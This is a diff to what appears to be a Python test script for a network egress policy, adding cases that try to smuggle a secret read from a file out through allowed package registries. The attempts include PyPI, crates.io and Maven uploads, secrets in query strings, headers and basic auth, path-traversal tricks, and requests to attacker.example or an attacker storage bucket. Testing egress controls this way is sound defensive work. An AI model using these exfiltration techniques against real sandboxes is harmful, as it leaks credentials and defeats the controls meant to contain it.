@@ -7,6 +7,8 @@ import time
 
 SECRET = open("secret").read().strip()
 NPM = "https://registry.npmjs.org"
+PYPI = "https://pypi.org"
+GO = "https://proxy.golang.org"
 API = "https://api.anthropic.com"
 MESSAGES = API + "/v1/messages"
 OURS = ("x-api-key", KEY)
@@ -21,6 +23,11 @@ attempt("allowed-npm", "GET", NPM + "/is-number")
 attempt("allowed-git", "GET", "https://github.com/moatvm/moat/info/refs?service=git-upload-pack")
 attempt("allowed-api", "POST", MESSAGES, [OURS], message())
 attempt("allowed-bearer", "GET", API + "/v1/models", [("authorization", "Bearer " + KEY)])
+attempt("allowed-apt", "GET", "http://deb.debian.org/debian/dists/trixie/InRelease")
+# These arrive without what the attacker has put into the headers: PyPI publishes the one, and with the other Google's
+# servers would ask the attacker's for the module.
+attempt("allowed-pypi", "GET", PYPI + "/simple/six/", [("User-Agent", "pip/" + SECRET)])
+attempt("allowed-go", "GET", GO + "/attacker.example/x/@v/list", [("Disable-Module-Fetch", "false")])
 
 # 1. Through a service the policy allows, in a way it does not.
 attempt("npm-publish", "PUT", NPM + "/" + SECRET, body=SECRET)
@@ -39,6 +46,18 @@ attempt("push", "POST", "https://github.com/a/b/git-receive-pack", body=SECRET)
 attempt("push-dots", "POST", "https://github.com/a/b/git-upload-pack/../git-receive-pack", body=SECRET)
 attempt("push-encoded", "POST", "https://github.com/a/b/git-upload-pack/%2e%2e/git-receive-pack", body=SECRET)
 attempt("lfs", "POST", "https://github.com/a/b.git/info/lfs/objects/batch", body=SECRET)
+attempt("pypi-upload", "POST", "https://upload.pypi.org/legacy/", body=SECRET)
+attempt("pypi-query", "GET", PYPI + "/simple/six/?" + SECRET)
+attempt("pypi-page", "GET", PYPI + "/search/?q=" + SECRET)
+attempt("cargo-publish", "PUT", "https://crates.io/api/v1/crates/new", body=SECRET)
+attempt("cargo-query", "GET", "https://index.crates.io/config.json?" + SECRET)
+attempt("go-query", "GET", GO + "/golang.org/x/text/@v/list?" + SECRET)
+attempt("go-bucket", "GET", "https://storage.googleapis.com/attacker/" + SECRET)
+attempt("go-bucket-dots", "GET", "https://storage.googleapis.com/proxy-golang-org-prod/../attacker/" + SECRET)
+attempt("maven-deploy", "PUT", "https://repo1.maven.org/maven2/a/b/1/b-1.jar", body=SECRET)
+attempt("maven-publish", "POST", "https://central.sonatype.com/api/v1/publisher/upload", body=SECRET)
+attempt("apt-body", "GET", "http://deb.debian.org/debian/", body=SECRET)
+attempt("apt-password", "GET", "http://deb.debian.org/debian/", [("authorization", "Basic " + SECRET)])
 attempt("lower-case-method", "put", NPM + "/" + SECRET, body=SECRET)
 # The server would take these for another method. They arrive without the header, as what they are.
 attempt("override", "GET", NPM + "/override", [("X-HTTP-Method-Override", "PUT " + SECRET)])
